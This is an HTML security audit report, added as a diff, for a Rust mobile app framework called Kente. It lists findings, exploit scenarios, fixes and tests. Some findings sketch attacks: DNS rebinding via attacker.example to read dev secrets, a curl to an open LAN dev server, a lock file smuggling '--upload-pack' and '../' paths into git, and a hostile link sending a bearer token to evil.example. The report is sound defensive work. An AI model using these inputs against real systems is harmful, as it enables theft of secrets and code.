@@ -1,0 +1,250 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Kente security audit, December 2026</title>
+<style>
+  :root {
+    --bg: #fbfaf7; --fg: #1d1c1a; --muted: #6b675f; --line: #e3dfd6; --card: #fff;
+    --crit: #8f1d1d; --high: #c2410c; --med: #a16207; --low: #2563eb; --info: #57534e;
+    --fixed: #15803d; --open: #b91c1c; --accepted: #57534e;
+  }
+  @media (prefers-color-scheme: dark) {
+    :root { --bg: #161513; --fg: #ece9e2; --muted: #a29d93; --line: #34312c; --card: #1f1d1a; }
+  }
+  * { box-sizing: border-box; }
+  body { margin: 0; font: 15px/1.55 system-ui, -apple-system, "Segoe UI", sans-serif; background: var(--bg); color: var(--fg); }
+  main { max-width: 1080px; margin: 0 auto; padding: 32px 20px 80px; }
+  h1 { font-size: 28px; margin: 0 0 4px; }
+  h2 { font-size: 21px; margin: 40px 0 12px; padding-top: 8px; border-top: 1px solid var(--line); }
+  h3 { font-size: 16px; margin: 24px 0 6px; }
+  p, li { max-width: 78ch; }
+  .sub { color: var(--muted); margin: 0 0 20px; }
+  nav.toc { background: var(--card); border: 1px solid var(--line); border-radius: 10px; padding: 12px 18px; }
+  nav.toc ol { margin: 6px 0; padding-left: 20px; }
+  code, .loc { font: 13px/1.4 ui-monospace, SFMono-Regular, Menlo, monospace; }
+  .loc { color: var(--muted); word-break: break-all; }
+  pre { background: var(--card); border: 1px solid var(--line); border-radius: 8px; padding: 12px; overflow-x: auto; font-size: 13px; }
+  .stats { display: grid; grid-template-columns: repeat(auto-fit, minmax(130px, 1fr)); gap: 10px; margin: 16px 0; }
+  .stat { background: var(--card); border: 1px solid var(--line); border-radius: 10px; padding: 10px 14px; }
+  .stat b { display: block; font-size: 24px; }
+  .stat span { color: var(--muted); font-size: 13px; }
+  .table-wrap { overflow-x: auto; border: 1px solid var(--line); border-radius: 10px; background: var(--card); }
+  table { border-collapse: collapse; width: 100%; min-width: 820px; }
+  th, td { text-align: left; vertical-align: top; padding: 9px 10px; border-bottom: 1px solid var(--line); }
+  th { font-size: 12px; text-transform: uppercase; letter-spacing: .04em; color: var(--muted); }
+  tr:last-child td { border-bottom: 0; }
+  .sev, .st { display: inline-block; font-size: 12px; font-weight: 600; padding: 2px 8px; border-radius: 999px; color: #fff; white-space: nowrap; }
+  .critical { background: var(--crit); } .high { background: var(--high); } .medium { background: var(--med); }
+  .low { background: var(--low); } .info { background: var(--info); }
+  .fixed { background: var(--fixed); } .open { background: var(--open); } .accepted { background: var(--accepted); }
+  .finding { background: var(--card); border: 1px solid var(--line); border-left: 4px solid var(--line); border-radius: 8px; padding: 12px 16px; margin: 14px 0; }
+  .finding.high-b { border-left-color: var(--high); } .finding.medium-b { border-left-color: var(--med); }
+  .finding.low-b { border-left-color: var(--low); } .finding.info-b { border-left-color: var(--info); }
+  .finding h3 { margin-top: 0; }
+  .kv { color: var(--muted); font-size: 13px; }
+  .ok { color: var(--fixed); font-weight: 600; }
+</style>
+</head>
+<body>
+<main>
+<h1>Kente security audit</h1>
+<p class="sub">December 2026. Scope: Rust runtime, VM and CLI; iOS FFI and Swift host; Android JNI and Kotlin host; dev server, <code>kente drive</code>, MCP server; packages; over-the-air updates; generated release apps. Branch <code>worktree-agent-a7b350b78d6676c66</code>.</p>
+
+<nav class="toc" aria-label="Contents">
+<strong>Contents</strong>
+<ol>
+  <li><a href="#summary">Summary</a></li>
+  <li><a href="#table">Findings table</a></li>
+  <li><a href="#fixed">Fixed findings in detail</a></li>
+  <li><a href="#open">Open and accepted findings</a></li>
+  <li><a href="#sound">What held up</a></li>
+  <li><a href="#method">Method and limits</a></li>
+  <li><a href="#verify">Verification</a></li>
+</ol>
+</nav>
+
+<h2 id="summary">1. Summary</h2>
+<div class="stats">
+  <div class="stat"><b>0</b><span>Critical</span></div>
+  <div class="stat"><b>4</b><span>High, all fixed</span></div>
+  <div class="stat"><b>7</b><span>Medium, 5 fixed</span></div>
+  <div class="stat"><b>8</b><span>Low</span></div>
+  <div class="stat"><b>3</b><span>Info</span></div>
+</div>
+<p>The worst problems were in the developer tooling, not in shipped apps: any web page open on a developer's Mac could read the app's source with its dev secrets from <code>kente dev</code> and drive the app, and with an iPhone on Wi-Fi anyone on the network could. Cloning a hostile project and running <code>kente check</code> handed attacker strings from <code>kente.lock</code> to git and the file system. In shipped apps, a server reply nested deep enough crashed any app that decoded JSON, and a client's <code>Authorization</code> header followed any full address passed through it.</p>
+<p>All High findings and five Mediums are fixed, each with a test. Design choices are recorded in <code>docs/08-decisions.md</code> ADR-049. Open items are listed with a recommendation.</p>
+
+<h2 id="table">2. Findings table</h2>
+<div class="table-wrap">
+<table>
+<thead><tr><th>ID</th><th>Severity</th><th>Status</th><th>Finding</th><th>Where</th></tr></thead>
+<tbody>
+<tr><td>H-01</td><td><span class="sev high">High</span></td><td><span class="st fixed">Fixed</span></td><td>Dev server readable and drivable by any web page (DNS rebinding, cross-site POST): <code>/source</code> carries dev secrets</td><td class="loc">crates/kente-cli/src/session.rs:327, :1488</td></tr>
+<tr><td>H-02</td><td><span class="sev high">High</span></td><td><span class="st fixed">Fixed</span></td><td>Dev server on <code>0.0.0.0</code> with no authentication when an iPhone runs over Wi-Fi</td><td class="loc">crates/kente-cli/src/run.rs:268</td></tr>
+<tr><td>H-03</td><td><span class="sev high">High</span></td><td><span class="st fixed">Fixed</span></td><td><code>kente.lock</code> fields reach git's options and paths outside the package cache, on plain <code>kente check</code></td><td class="loc">crates/kente-cli/src/pkg.rs:237, :642; crates/kente-types/src/packages.rs:526, :653</td></tr>
+<tr><td>H-04</td><td><span class="sev high">High</span></td><td><span class="st fixed">Fixed</span></td><td>JSON parser recursion is unbounded: a deep reply overflows the stack and kills the app</td><td class="loc">crates/kente-vm/src/builtins.rs:1318</td></tr>
+<tr><td>M-01</td><td><span class="sev medium">Medium</span></td><td><span class="st fixed">Fixed</span></td><td><code>RichText</code> HTML nesting unbounded: stack overflow walking or dropping the tree</td><td class="loc">crates/kente-runtime/src/html.rs:154</td></tr>
+<tr><td>M-02</td><td><span class="sev medium">Medium</span></td><td><span class="st fixed">Fixed</span></td><td><code>http.client</code> headers and <code>refresh</code> sent to any origin given as a full address</td><td class="loc">crates/kente-runtime/src/http.rs:184, :456; stream.rs:118</td></tr>
+<tr><td>M-03</td><td><span class="sev medium">Medium</span></td><td><span class="st fixed">Fixed</span></td><td>Panics in start, reload and update calls cross <code>extern "C"</code>/JNI and abort; an update panicking at launch retried</td><td class="loc">hosts/ios/ffi/src/lib.rs:273, :304; hosts/android/jni/src/lib.rs:133</td></tr>
+<tr><td>M-04</td><td><span class="sev medium">Medium</span></td><td><span class="st fixed">Fixed</span></td><td>Android <code>WebView</code> page opens any non-web URL (other apps, deep links) without a tap</td><td class="loc">hosts/android/kente/src/main/java/dev/kente/ViewRenderer.kt:1098</td></tr>
+<tr><td>M-05</td><td><span class="sev medium">Medium</span></td><td><span class="st fixed">Fixed</span></td><td><code>publish-update --new-key</code> writes the private signing key to a world-readable <code>.env</code> that older projects don't ignore</td><td class="loc">crates/kente-cli/src/ota.rs:485, :530</td></tr>
+<tr><td>M-06</td><td><span class="sev medium">Medium</span></td><td><span class="st open">Open</span></td><td>Queued offline writes persist the client's headers (bearer tokens) in plain stored state, which backups carry</td><td class="loc">crates/kente-runtime/src/http.rs:640</td></tr>
+<tr><td>M-07</td><td><span class="sev medium">Medium</span></td><td><span class="st open">Open</span></td><td>No dependency advisory scan: <code>cargo audit</code> isn't installed and CI has none</td><td class="loc">Cargo.lock</td></tr>
+<tr><td>L-01</td><td><span class="sev low">Low</span></td><td><span class="st fixed">Fixed</span></td><td>Update bundle unpack adds an untrusted length without overflow check (after signature check)</td><td class="loc">crates/kente-host/src/updates.rs:299</td></tr>
+<tr><td>L-02</td><td><span class="sev low">Low</span></td><td><span class="st fixed">Fixed</span></td><td>JSON rejects surrogate pairs (any escaped emoji) and misreads <code>\b</code>, <code>\f</code></td><td class="loc">crates/kente-vm/src/builtins.rs:1318</td></tr>
+<tr><td>L-03</td><td><span class="sev low">Low</span></td><td><span class="st open">Open</span></td><td>OTA freeze on fresh installs: before a phone has acted on any manifest, an old signed one is taken</td><td class="loc">crates/kente-host/src/updates.rs:553</td></tr>
+<tr><td>L-04</td><td><span class="sev low">Low</span></td><td><span class="st open">Open</span></td><td>iPhone dev host loads code over cleartext Wi-Fi (MITM injects code into the dev host)</td><td class="loc">hosts/ios/devhost/Info.plist:40</td></tr>
+<tr><td>L-05</td><td><span class="sev low">Low</span></td><td><span class="st open">Open</span></td><td>Any app on an Android test device can reach the dev server through <code>adb reverse</code> (loopback, no token)</td><td class="loc">crates/kente-cli/src/run.rs:317</td></tr>
+<tr><td>L-06</td><td><span class="sev low">Low</span></td><td><span class="st open">Open</span></td><td>Dev hosts write asset names from the server without checking for <code>..</code></td><td class="loc">hosts/ios/devhost/DevApp.swift:36; hosts/android/devhost/.../DevActivity.kt:54</td></tr>
+<tr><td>L-07</td><td><span class="sev low">Low</span></td><td><span class="st open">Open</span></td><td>Release builds log every request URL (query strings included) to logcat / the device log</td><td class="loc">crates/kente-runtime/src/http.rs:830; KenteActivity.kt:395</td></tr>
+<tr><td>L-08</td><td><span class="sev low">Low</span></td><td><span class="st accepted">Accepted</span></td><td>Generated Android release manifest has <code>allowBackup="true"</code></td><td class="loc">crates/kente-cli/src/android.rs:909</td></tr>
+<tr><td>I-01</td><td><span class="sev info">Info</span></td><td><span class="st open">Verify</span></td><td>iOS: Authorization on cross-host redirects relies on URLSession's default; not tested</td><td class="loc">hosts/ios/Sources/Kente/KenteNative.swift:152</td></tr>
+<tr><td>I-02</td><td><span class="sev info">Info</span></td><td><span class="st accepted">Accepted</span></td><td>MCP tools pass agent strings as <code>kente</code> arguments; one starting with <code>-</code> reads as a flag (no shell, trusted client)</td><td class="loc">crates/kente-cli/src/mcp.rs:917</td></tr>
+<tr><td>I-03</td><td><span class="sev info">Info</span></td><td><span class="st accepted">Accepted</span></td><td>Sign-in <code>state</code>/verifier fall back to a clock-seeded mix if <code>/dev/urandom</code> can't be read</td><td class="loc">crates/kente-runtime/src/auth.rs:833</td></tr>
+</tbody>
+</table>
+</div>
+
+<h2 id="fixed">3. Fixed findings in detail</h2>
+
+<div class="finding high-b">
+<h3>H-01 Dev server open to any web page <span class="sev high">High</span> <span class="st fixed">Fixed</span></h3>
+<p class="kv">crates/kente-cli/src/session.rs (handle, <code>Ask::allowed</code>), commit 0f029e2</p>
+<p><b>Exploit.</b> While <code>kente dev</code> runs, the developer visits a page. The page uses DNS rebinding (<code>attacker.example</code> resolving to 127.0.0.1) and fetches <code>http://attacker.example:7700/source</code>: the server didn't check <code>Host</code>, so it answered with every file of the program and <code>.kente/env</code>, which holds dev's resolved <code>[secrets]</code> from <code>.env</code>. Without rebinding, a plain cross-site <code>fetch(..., {method: "POST", mode: "no-cors", body: '["tap","Pay"]'})</code> to <code>/drive</code> drove the app, and <code>/upload</code> wrote files.</p>
+<p><b>Fix.</b> Every request is checked before routing: <code>Host</code> must be localhost, 127.0.0.1, [::1] or the LAN address; a foreign <code>Origin</code> is refused; <code>Sec-Fetch-Site: cross-site|same-site</code> is refused except GET <code>/</code> and <code>/auth</code> (a sign-in coming back). <b>Test:</b> <code>session::tests::only_this_computer_and_its_phone_are_answered</code>.</p>
+</div>
+
+<div class="finding high-b">
+<h3>H-02 Dev server unauthenticated on the LAN <span class="sev high">High</span> <span class="st fixed">Fixed</span></h3>
+<p class="kv">crates/kente-cli/src/run.rs:268, session.rs, commit 0f029e2</p>
+<p><b>Exploit.</b> <code>kente dev --ios</code> with a physical iPhone binds <code>0.0.0.0</code>. Anyone on the same caf&eacute; Wi-Fi runs <code>curl http://&lt;mac&gt;:7700/source</code> and gets the code and secrets, or holds <code>/drive-next</code> to steal driver commands.</p>
+<p><b>Fix.</b> A 128-bit token per session. Requests from a non-loopback peer must start with <code>/t/&lt;token&gt;</code>; the token goes to the iPhone in <code>KENTE_DEV_SERVER</code>. The Swift dev host already builds <code>server + path</code>, so no host change. Same test as H-01.</p>
+</div>
+
+<div class="finding high-b">
+<h3>H-03 kente.lock reaches git options and outside the cache <span class="sev high">High</span> <span class="st fixed">Fixed</span></h3>
+<p class="kv">crates/kente-types/src/packages.rs (<code>safe_git_url</code>, <code>valid_rev</code>, <code>parse_lock</code>), crates/kente-cli/src/pkg.rs, commit 06f6419</p>
+<p><b>Exploit.</b> A hostile repository ships <code>kente.lock</code> with <code>name = "../../../Library/Something"</code> or <code>source = "git+--upload-pack=..."</code> and a non-hex <code>rev</code>. <code>kente check</code> (and an editor running it) calls <code>pkg::ensure</code>, which cloned the URL as an argument without <code>--</code> into <code>~/.kente/packages/&lt;name&gt;/...</code>. A multi-byte <code>rev</code> also panicked on <code>&amp;rev[..12]</code>.</p>
+<p><b>Fix.</b> The lock is validated when parsed (package names, hex commits, allowed address forms, no <code>-</code> prefix, no <code>::</code> transports); kente.toml's <code>git</code>, <code>tag</code>, <code>rev</code> too; <code>checkout</code> re-checks; every git call gets <code>--</code>. <b>Test:</b> <code>packages::tests::a_lock_cant_reach_git_options_or_outside_the_cache</code>.</p>
+</div>
+
+<div class="finding high-b">
+<h3>H-04 JSON nesting overflows the stack <span class="sev high">High</span> <span class="st fixed">Fixed</span></h3>
+<p class="kv">crates/kente-vm/src/builtins.rs (<code>json::parse</code>), commit 3cdad2b</p>
+<p><b>Exploit.</b> Any server the app talks to (or user content it relays, or a MITM on a cleartext dev call) replies with <code>[[[[...</code> a few hundred thousand deep. <code>res.json&lt;T&gt;()</code> recursed once per level; the stack overflow is a SIGSEGV, not a catchable panic, so the release app dies, and dies again on every retry.</p>
+<p><b>Fix.</b> Depth limit 256; deeper text doesn't parse (a normal decode error). <b>Test:</b> <code>json::tests::deep_nesting_is_refused_not_a_stack_overflow</code> (a 1,000,000-deep input).</p>
+</div>
+
+<div class="finding medium-b">
+<h3>M-01 RichText HTML depth <span class="sev medium">Medium</span> <span class="st fixed">Fixed</span></h3>
+<p class="kv">crates/kente-runtime/src/html.rs:154, commit 3cdad2b</p>
+<p><b>Exploit.</b> An article from a CMS (or a comment) with 200,000 nested <code>&lt;div&gt;</code> crashed the app in <code>walk</code> or in the tree's recursive drop.</p>
+<p><b>Fix.</b> Start tags past 128 deep are read as part of the text around them. <b>Test:</b> <code>html::tests::deep_nesting_keeps_the_words_and_the_stack</code>.</p>
+</div>
+
+<div class="finding medium-b">
+<h3>M-02 Client headers leak to other origins <span class="sev medium">Medium</span> <span class="st fixed">Fixed</span></h3>
+<p class="kv">crates/kente-runtime/src/http.rs:184, :456; stream.rs:118, commit 0dcb240</p>
+<p><b>Exploit.</b> <code>api = http.client(base: "https://api.bank", headers: ["Authorization": "Bearer ..."])</code>; the app follows a <code>next</code> link from a reply with <code>api.get(page.next)</code>. A compromised or hostile reply sets <code>next</code> to <code>https://evil.example/</code> and receives the bearer token; a 401 there also ran <code>refresh</code>.</p>
+<p><b>Fix.</b> The client's headers and <code>refresh</code> apply only on the <code>base</code>'s origin (ADR-049); the call's own headers still go. <b>Tests:</b> <code>a_clients_headers_stay_on_its_server</code>, <code>a_full_address_elsewhere_goes_without_the_clients_token</code>.</p>
+</div>
+
+<div class="finding medium-b">
+<h3>M-03 Panics across the FFI <span class="sev medium">Medium</span> <span class="st fixed">Fixed</span></h3>
+<p class="kv">hosts/ios/ffi/src/lib.rs, hosts/android/jni/src/lib.rs, crates/kente-host/src/updates.rs, commit 3c63e0c</p>
+<p><b>Exploit.</b> Event calls were wrapped in <code>catch_unwind</code>, but <code>kente_start</code>, <code>kente_start_embedded</code> (which runs <code>app.launch()</code>), <code>kente_reload</code> and the update calls were not. Unwinding out of <code>extern "C"</code> aborts the process (Rust 1.81+), so a runtime bug hit during launch of an OTA update crashed at start, twice, before the try counter rolled it back.</p>
+<p><b>Fix.</b> A <code>guard</code> wraps those entry points on both hosts; a panic becomes the runtime error, and <code>updates::failed_to_start</code> marks a panicking update for rollback at once. Covered by the device runs.</p>
+</div>
+
+<div class="finding medium-b">
+<h3>M-04 Android WebView opens other apps by itself <span class="sev medium">Medium</span> <span class="st fixed">Fixed</span></h3>
+<p class="kv">hosts/android/kente/.../ViewRenderer.kt:1098, commit c4c4300</p>
+<p><b>Exploit.</b> A page shown in <code>WebView(url)</code> runs <code>location = "otherbank://transfer?..."</code> or <code>market://...</code>; <code>shouldOverrideUrlLoading</code> sent every non-web URL to <code>startActivity</code>, no tap needed.</p>
+<p><b>Fix.</b> Non-web schemes open only on <code>request.hasGesture()</code>, and never <code>intent:</code>, <code>file:</code> or <code>content:</code>.</p>
+</div>
+
+<div class="finding medium-b">
+<h3>M-05 Update signing key file permissions <span class="sev medium">Medium</span> <span class="st fixed">Fixed</span></h3>
+<p class="kv">crates/kente-cli/src/ota.rs:530, commit a4807a6</p>
+<p><b>Exploit.</b> <code>--new-key</code> appended the ed25519 seed to <code>.env</code> with mode 0644 and, in a project made before <code>kente new</code> wrote <code>.gitignore</code>, nothing kept it out of a commit. Whoever has it can push code to every installed app.</p>
+<p><b>Fix.</b> <code>keep_secret</code> sets 0600 and adds <code>.env</code> to <code>.gitignore</code>. <b>Test:</b> <code>a_new_key_stays_private_and_out_of_git</code>.</p>
+</div>
+
+<div class="finding low-b">
+<h3>L-01, L-02 <span class="sev low">Low</span> <span class="st fixed">Fixed</span></h3>
+<p><code>unpack</code> now uses <code>checked_add</code> for each file's end (reachable only after the signature and hash check); tested with <code>usize::MAX</code>. JSON reads surrogate pairs (<code>😀</code>) and <code>\b</code>, <code>\f</code>; a high surrogate without its low half is refused.</p>
+</div>
+
+<h2 id="open">4. Open and accepted findings</h2>
+
+<div class="finding medium-b">
+<h3>M-06 Bearer tokens at rest in queued writes <span class="sev medium">Medium</span> <span class="st open">Open</span></h3>
+<p><code>queue: true</code> writes are saved with the client's headers (<code>save_queue</code>) in ordinary stored state, so an <code>Authorization</code> token sits in the app's SQLite file and in device backups (L-08), outside the Keychain/Keystore that <code>secure stored state</code> uses. <b>Recommendation:</b> keep the client headers of queued writes in the secure store (<code>secure</code> native module) keyed by the queue entry, or drop them and re-read the live client's headers on replay (a restart then needs the app to recreate its client before replay). Needs a design choice on replay after restart; not changed here.</p>
+</div>
+
+<div class="finding medium-b">
+<h3>M-07 No dependency advisory scan <span class="sev medium">Medium</span> <span class="st open">Open</span></h3>
+<p><code>cargo audit</code> isn't installed on this machine, and installing a global tool was out of scope. Nothing in CI checks <code>Cargo.lock</code> against RustSec. <b>Recommendation:</b> add <code>cargo audit</code> (or <code>cargo deny check advisories</code>) to CI. Direct security-relevant crates: <code>ed25519-dalek</code> (updates), <code>jni 0.21.1</code>, <code>wgpu</code> (games), bundled SQLite.</p>
+</div>
+
+<div class="finding low-b">
+<h3>L-03 OTA freeze on a fresh install <span class="sev low">Low</span> <span class="st open">Open</span></h3>
+<p>Replays are refused by the manifest's <code>sequence</code>, but a phone that has never acted on one starts at 0, so a network attacker serving an old signed manifest can hold it on an old (since rolled back) update for that app version. HTTPS on the updates host blocks this. <b>Recommendation:</b> a signed <code>expires</code> time in the manifest (TUF's timestamp role); needs a manifest format version and an ADR. Documented on the updates page.</p>
+</div>
+
+<div class="finding low-b">
+<h3>L-04 to L-07 <span class="sev low">Low</span> <span class="st open">Open</span></h3>
+<ul>
+  <li><b>L-04</b> The iPhone dev host fetches code over HTTP on the LAN (<code>NSAllowsArbitraryLoads</code> in the dev host only). An ARP-spoofing attacker can inject code into the dev host. Dev builds only; the dev-mode page now says to use a trusted network.</li>
+  <li><b>L-05</b> With <code>adb reverse</code>, any app installed on the Android test device can connect to its <code>127.0.0.1:7700</code> and read <code>/source</code>. Fix would pass the token to the Android dev host with <code>am start --es</code>.</li>
+  <li><b>L-06</b> Dev hosts write <code>/assets</code> names under their caches folder without rejecting <code>..</code>. Only the (now authenticated) dev server supplies them.</li>
+  <li><b>L-07</b> Release builds keep runtime log lines such as <code>GET https://...?key=...</code> and the Android host prints them with <code>Log.i</code>. Recommendation: log request paths without query strings in release.</li>
+</ul>
+</div>
+
+<div class="finding low-b">
+<h3>L-08 allowBackup <span class="sev low">Low</span> <span class="st accepted">Accepted</span></h3>
+<p>Plain stored state is backed up, as iOS backs up an app's container; people expect their data on a new phone. <code>secure stored state</code> is AES-GCM under a non-exportable Keystore key, so a restored copy can't be read (the host returns none). Revisit with M-06.</p>
+</div>
+
+<div class="finding info-b">
+<h3>I-01 to I-03 <span class="sev info">Info</span></h3>
+<ul>
+  <li><b>I-01</b> Android's <code>HttpURLConnection</code> (OkHttp inside) drops <code>Authorization</code> when a redirect changes host. iOS uses <code>URLSession.shared</code> with no redirect delegate; add a test against a redirecting mock server, and a <code>willPerformHTTPRedirection</code> delegate that strips credentials across origins if it doesn't.</li>
+  <li><b>I-02</b> The MCP server never uses a shell; arguments go through <code>Command::args</code>. An agent can pass <code>--flag</code>-looking values to <code>kente</code> itself, which is the agent's own tool.</li>
+  <li><b>I-03</b> The fallback only runs if <code>/dev/urandom</code> can't be opened, which doesn't happen on iOS or Android.</li>
+</ul>
+</div>
+
+<h2 id="sound">5. What held up</h2>
+<ul>
+  <li><b>unsafe:</b> only in <code>hosts/ios/ffi</code>, <code>hosts/android/jni</code> and the generated release crates; every block has a <code>// SAFETY:</code> comment. Pointers from Swift are copied before return; strings returned are <code>malloc</code>/<code>CString</code> pairs freed by the right side.</li>
+  <li><b>Op buffers:</b> the Rust side's buffer is valid until the next call; both hosts copy it before applying (<code>KenteNative.ops</code>, <code>ViewRenderer.owned</code>), so a re-entrant call while applying (a text field reporting a change) can't free what is being read.</li>
+  <li><b>Updates:</b> ed25519 over every manifest field, SHA-512 and size of the bundle, re-verified at every launch; <code>..</code>, empty and absolute names refused; sequence numbers stop replays; crash rollback.</li>
+  <li><b>Release apps:</b> iOS has no ATS exceptions; Android targets SDK 36 (cleartext off) and isn't debuggable; the compiler, drive and dev features are out of release builds; crash details aren't shown in release.</li>
+  <li><b>Secrets at rest:</b> <code>secure stored state</code> is in the Keychain (<code>AfterFirstUnlockThisDeviceOnly</code>) and AES-GCM with an AndroidKeyStore key; the preview keeps it in memory. <code>[secrets]</code> are documented as extractable from any app.</li>
+  <li><b>Web content:</b> <code>RichText</code> drops scripts, styles and forms, and allows only http, https, mailto and tel links; WebViews load only http(s), expose no JavaScript bridge, and Android's has file and content access off.</li>
+  <li><b>Files:</b> <code>files.*</code> and <code>http.download(to:)</code> accept only relative paths of normal components; the dev server's <code>/file</code> canonicalises into its uploads folder and <code>/asset/</code> serves only listed names.</li>
+  <li><b>Sign-in:</b> PKCE, <code>state</code> and <code>nonce</code> from <code>/dev/urandom</code>, all checked on return.</li>
+  <li><b>Build tools:</b> no shell anywhere in the CLI; every external program gets an argument list.</li>
+</ul>
+
+<h2 id="method">6. Method and limits</h2>
+<p>Manual review of every <code>unsafe</code> block and FFI entry point, every parser of outside input (JSON, HTML, HTTP replies, update manifests and bundles, kente.lock and kente.toml dependencies, dev-server requests), the dev server's routes, the MCP tools, package fetching, release-build generation (Android manifest, Gradle, R8 rules, Xcode project, Info.plist), and the iOS and Android host code for networking, WebView, secure storage and updates. Exploit scenarios were checked against the code; fixes come with regression tests. Not covered: a dynamic test of URLSession's redirect behaviour (I-01), fuzzing of the new limits beyond the unit tests, and an advisory scan (M-07).</p>
+
+<h2 id="verify">7. Verification</h2>
+<pre id="verify-log">$ cargo fmt --check                                   ok
+$ cargo clippy --workspace --all-targets -- -D warnings  ok
+$ cargo test --workspace                              every suite ok, 0 failed
+$ cargo build -q --release -p kente-cli               ok
+$ target/release/kente check examples/                checked 26 files: no errors
+$ target/release/kente test examples/                 113 passed
+$ hosts/ios/devhost/build.sh                          installed on the booted simulator
+$ kente test --ios --simulator examples/              112 passed, 1 skipped
+$ hosts/android/devhost/build.sh (emulator-5554)      installed
+$ kente test --android examples/                      112 passed, 1 skipped</pre>
+</main>
+</body>
+</html>
